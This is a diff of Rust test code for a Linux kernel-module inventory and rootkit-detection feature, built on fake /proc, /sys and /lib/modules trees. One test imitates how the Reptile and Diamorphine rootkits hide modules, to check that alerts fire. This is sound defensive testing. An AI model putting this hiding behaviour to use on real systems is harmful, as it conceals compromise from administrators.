+        assert_eq!(lvl("/usr/bin/modprobe"), Level::Review, "missing");
+    }
+
+    /// A module tree for one release with a little of everything: indexed and unindexed files, a
+    /// DKMS module, a built-in one, blocks in modprobe.d and on the command line, loaded modules
+    /// with and without files, and a boot list.
+    fn kernel_tree(tag: &str, extra: &[(&str, &str)]) -> Root {
+        let rel = "6.8.0-49-generic";
+        let m = |p: &str| format!("/lib/modules/{rel}/{p}");
+        let mut files: Vec<(String, String)> = vec![
+            ("/proc/sys/kernel/osrelease".into(), format!("{rel}\n")),
+            (m("modules.dep"), "kernel/fs/udf/udf.ko.zst: kernel/lib/crc-itu-t.ko.zst\nkernel/lib/crc-itu-t.ko.zst:\nkernel/drivers/usb/storage/usb-storage.ko.zst:\nupdates/dkms/zfs.ko.zst:\nkernel/sound/pcspkr.ko:\n".into()),
+            (m("modules.builtin"), "kernel/fs/ext4/ext4.ko\n".into()),
+            (m("kernel/fs/udf/udf.ko.zst"), String::new()),
+            (m("kernel/lib/crc-itu-t.ko.zst"), String::new()),
+            (m("kernel/drivers/usb/storage/usb-storage.ko.zst"), String::new()),
+            (m("kernel/sound/pcspkr.ko"), String::new()),
+            (m("updates/dkms/zfs.ko.zst"), String::new()),
+            (m("kernel/drivers/net/rtl_fix.ko"), String::new()), // not indexed: dropped in by hand
+            ("/etc/modprobe.d/60-ctrlpanel-hardening.conf".into(), "install usb-storage /bin/false\nblacklist usb-storage\n".into()),
+            ("/etc/modprobe.d/blacklist.conf".into(), "blacklist pcspkr\n".into()),
+            ("/proc/cmdline".into(), "ro quiet module_blacklist=udf\n".into()),
+            ("/proc/modules".into(), "zfs 6463488 6 - Live 0x0000000000000000 (PO)\nsysfs_only_ok 16384 0 - Live 0x0\nghost 16384 0 - Live 0x0 (OE)\n".into()),
+            ("/sys/module/zfs/initstate".into(), "live\n".into()),
+            ("/sys/module/zfs/taint".into(), "PO\n".into()),
+            ("/sys/module/sysfs_only_ok/initstate".into(), "live\n".into()),
+            ("/sys/module/ghost/initstate".into(), "live\n".into()),
+            ("/sys/module/ghost/taint".into(), "OE\n".into()),
+            ("/sys/module/ext4/parameters/x".into(), "1\n".into()), // built in: no initstate
+            ("/etc/modules-load.d/zfs.conf".into(), "zfs\nnot_a_module\n".into()),
+        ];
+        files.extend(extra.iter().map(|(a, b)| (a.to_string(), b.to_string())));
+        let refs: Vec<(&str, &str)> = files.iter().map(|(a, b)| (a.as_str(), b.as_str())).collect();
+        tree(tag, &refs)
+    }
+
+    /// Each module's state, origin and boot file, and the findings for an unindexed file, a loaded
+    /// module without a file, and a boot entry for a missing module.
+    #[test]
+    fn inventory_states_and_findings() {
+        let root = kernel_tree("inv", &[("/proc/sys/kernel/tainted", "12289\n")]); // P | O | E
+        let inv = inventory(&root);
+        assert_eq!(inv.dir.as_deref(), Some("/lib/modules/6.8.0-49-generic"));
+        let st = |n: &str| inv.modules.iter().find(|m| m.name == n).map(|m| (m.state, m.origin)).unwrap_or_else(|| panic!("no {n}"));
+        assert_eq!(st("usb_storage"), ("blocked", "in-tree"), "dashes and underscores are the same module");
+        assert_eq!(st("pcspkr"), ("blacklisted", "in-tree"));
+        assert_eq!(st("udf"), ("blocked", "in-tree"), "module_blacklist= on the command line");
+        assert_eq!(st("crc_itu_t"), ("can load", "in-tree"));
+        assert_eq!(st("zfs"), ("loaded", "dkms"));
+        assert_eq!(st("ext4"), ("built in", "in-tree"));
+        assert_eq!(st("ghost"), ("loaded", "no file"));
+        assert_eq!(inv.modules.iter().find(|m| m.name == "zfs").unwrap().at_boot, "/etc/modules-load.d/zfs.conf");
+        let f = |what: &str| inv.findings.iter().any(|h| h.what.contains(what) || h.place.contains(what));
+        assert!(f("rtl_fix"), "unindexed file: {:#?}", inv.findings);
+        assert!(f("loaded, with no file"), "{:#?}", inv.findings);
+        assert!(f("not_a_module"));
+        assert!(!inv.findings.iter().any(|h| h.kind == "taint"), "O and E are accounted for by ghost and zfs");
+    }
+
+    /// In sysfs but not /proc/modules is an alert; gone from both leaves only an unaccounted taint
+    /// flag.
+    #[test]
+    fn hidden_modules_and_unaccounted_taint() {
+        // Reptile-style: unlinked from the module list, still in sysfs
+        let root = kernel_tree("hidden", &[("/sys/module/reptile_mod/initstate", "live\n"), ("/sys/module/reptile_mod/taint", "OE\n"), ("/proc/sys/kernel/tainted", "12288\n")]);
+        let v = visibility(&root);
+        assert!(v.iter().any(|h| h.level == Level::Alert && h.place == "module reptile_mod"), "{v:#?}");
+        // Diamorphine-style: gone from both, only the taint is left
+        let root = kernel_tree("taint", &[("/proc/modules", "zfs 6463488 6 - Live 0x0 (PO)\n"), ("/proc/sys/kernel/tainted", "8193\n")]);
+        std::fs::remove_dir_all(root.p("/sys/module/ghost")).unwrap();
+        std::fs::remove_dir_all(root.p("/sys/module/sysfs_only_ok")).unwrap();
+        let v = visibility(&root);
+        assert!(v.iter().any(|h| h.kind == "taint" && h.what.starts_with('E')), "{v:#?}");
+        assert!(!v.iter().any(|h| h.kind == "hidden"), "{v:#?}");
+    }
+
+    /// modinfo output for two files, with a repeated key.
+    #[test]
+    fn modinfo_blocks() {
+        let out = "filename:       /lib/modules/6.8.0/updates/dkms/zfs.ko.zst\nlicense:        CDDL\nsigner:         Build time autogenerated kernel key\nsig_id:         PKCS#7\nfilename:       /lib/modules/6.8.0/extra/x.ko\nalias:          a\nalias:          b\n";
+        let v = parse_modinfo(out);
+        assert_eq!(v.len(), 2);
+        assert_eq!(v[0]["signer"], "Build time autogenerated kernel key");
+        assert!(!v[1].contains_key("signer"));
+        assert_eq!(v[1]["alias"], "a, b");
+    }
+}
+
+/// Against a real module tree: `CTRLPANEL_KROOT=/path cargo test -- --ignored real_tree`.
+/// The tree is a kernel package unpacked with depmod run on it, plus /proc and /sys files.
+#[cfg(test)]
+#[test]
+#[ignore]
+fn real_tree() {
+    let Ok(dir) = std::env::var("CTRLPANEL_KROOT") else { return };
+    let root = Root(std::path::PathBuf::from(dir));
+    let inv = inventory(&root);
+    let count = |s: &str| inv.modules.iter().filter(|m| m.state == s).count();
+    println!("kernel {} in {:?}: {} modules: {} loaded, {} can load, {} blacklisted, {} blocked, {} built in", inv.release, inv.dir, inv.modules.len(), count("loaded"), count("can load"), count("blacklisted"), count("blocked"), count("built in"));
+    for h in inv.settings.iter().chain(&inv.findings) {
+        println!("{:7} {:12} {} | {}", h.level.label(), h.kind, h.place, h.what);
+    }
+    for d in inv.config.iter().filter(|d| d.verdict.is_some()) {
+        println!("modprobe.d {} {} {} {:?}", d.place(), d.cmd, d.module, d.verdict);
+    }
+    let origins: BTreeSet<&str> = inv.modules.iter().map(|m| m.origin).collect();
+    println!("origins: {origins:?}");
+    assert!(inv.dir.is_some() && inv.modules.len() > 900);
+}
